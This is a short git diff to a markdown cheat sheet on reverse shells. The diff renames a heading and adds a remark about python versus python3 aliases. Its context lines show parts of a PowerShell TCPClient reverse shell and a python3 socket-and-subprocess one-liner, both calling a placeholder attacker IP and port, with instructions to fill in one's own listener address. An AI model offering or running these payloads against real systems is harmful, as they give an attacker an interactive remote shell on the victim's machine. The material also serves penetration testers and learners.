@@ -9,7 +9,7 @@ $client = New-Object System.Net.Sockets.TCPClient('ATTACKERIP',ATTACKERPORT); $s
 
 Just replace the above ATTACKERIP with the IP of the device to use the reverse shell and the ATTACKERPORT for the port for the reverse shell.
 
-# Python Reverse Shells
+# Python3 Reverse Shells
 Python3 is pretty standard on most Linux distros, so having this in your back pocket can come in handy. Here is an example of a Python reverse shell:
 
 ```python
@@ -17,4 +17,4 @@ python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SO
 
 ```
 
-Once again, replace the ATTACKING-IP and the port next to it to what you actually want to use for your IP and port.
+Once again, replace the ATTACKING-IP and the port next to it to what you actually want to use for your IP and port. Also keep in mind, the distro might just call it python and not python3, depending on if they have other aliases installed.
